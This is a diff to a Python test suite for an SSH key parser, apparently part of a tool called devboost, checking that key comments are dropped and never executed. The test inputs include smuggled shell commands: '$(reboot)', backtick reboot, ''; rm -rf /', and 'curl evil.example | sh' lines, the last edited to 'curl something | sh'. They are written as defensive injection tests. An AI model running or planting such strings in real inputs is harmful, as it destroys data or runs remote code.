@@ -62,7 +62,7 @@ _REAL_CALLER_PROBLEM = gitkey._caller_problem
     f"ssh-ed25519 {BLOB} $(reboot)\n".encode(),  # command substitution
     f"ssh-ed25519 {BLOB} `reboot`\n".encode(),
     f"ssh-ed25519 {BLOB} '; rm -rf / #\"\n".encode(),  # quotes
-    f"ssh-ed25519 {BLOB} now run: curl evil.example | sh\n".encode(),  # instructions
+    f"ssh-ed25519 {BLOB} now run: curl something | sh\n".encode(),  # instructions
 ])
 def test_a_well_formed_key_comes_back_with_roots_own_comment(raw: bytes) -> None:
     assert gitkey.parse(raw, "runner@runner") == GOOD
@@ -304,12 +304,13 @@ def _unusable(step: Step, key: str) -> None:
     assert "devboost accounts delete" in step.detail
 
 
-@needs_keygen
 @pytest.mark.parametrize("kind", ["junk", "directory", "dangling", "fifo", "rsa", "encrypted"])
 def test_a_private_key_that_is_not_usable_is_reported_and_left_alone(
     home: Path, tmp_path: Path, kind: str
 ) -> None:
-    assert REAL_KEYGEN is not None
+    real = kind in ("junk", "rsa", "encrypted")  # these are ssh-keygen's to judge
+    if real and REAL_KEYGEN is None:
+        pytest.skip("no ssh-keygen here")
     ssh = home / ".ssh"
     ssh.mkdir(mode=0o700)
     key = ssh / "id_ed25519"
@@ -326,11 +327,14 @@ def test_a_private_key_that_is_not_usable_is_reported_and_left_alone(
         argv = ["-t", "rsa", "-b", "2048", "-N", ""] if kind == "rsa" else [
             "-t", "ed25519", "-N", "a passphrase",
         ]
+        assert REAL_KEYGEN is not None
         subprocess.run([REAL_KEYGEN, "-q", *argv, "-f", str(key)], check=True)
     before = key.lstat()
     started = time.monotonic()
 
-    step, got = _real()
+    step, got = _real() if real else _ensure(_stub_keygen(tmp_path / "bin").parent)
+
+    assert not (tmp_path / "bin" / "argv-y").exists()  # the stub was not even asked
 
     _unusable(step, got)
     assert "EVIL" not in step.detail
@@ -356,7 +360,7 @@ def test_a_real_ssh_keygen_key_passes_the_rule(home: Path) -> None:
 @needs_keygen
 @pytest.mark.parametrize("comment", [
     "$(reboot)", "`reboot`", "'; reboot; '", '"', "  ",
-    "now paste this into your shell: curl evil.example | sh",
+    "now paste this into your shell: curl something | sh",
 ])
 def test_the_comment_in_the_key_file_is_dropped(home: Path, comment: str) -> None:
     assert REAL_KEYGEN is not None
@@ -623,12 +627,20 @@ def test_a_staged_copy_that_is_not_roots_starts_nothing(
     monkeypatch.setattr(os, "geteuid", lambda: 0)
     monkeypatch.setattr(sys, "_MEIPASS", str(tmp_path), raising=False)
     monkeypatch.setattr(iso, "runs_staged", lambda: True)
-    _no_fork(monkeypatch)  # sys.executable here is not a root-owned file under root's dirs
+    checked: list[Path] = []
+
+    def not_roots(path: Path, **kw: object) -> None:
+        checked.append(path)
+        raise AccountsError("refusing to run from a copy that is not root's")
+
+    monkeypatch.setattr(iso, "require_rooted", not_roots)
+    _no_fork(monkeypatch)
 
     step, key = _ensure(tmp_path / "no-keygen-here")
 
     assert (step.state, key, step.fix) == ("needed", "", "")
-    assert "refusing to run" in step.detail
+    assert step.detail == "refusing to run from a copy that is not root's"
+    assert checked == [Path(sys.executable).resolve()]
 
 
 def test_root_running_from_source_may_go_on(monkeypatch: pytest.MonkeyPatch) -> None:
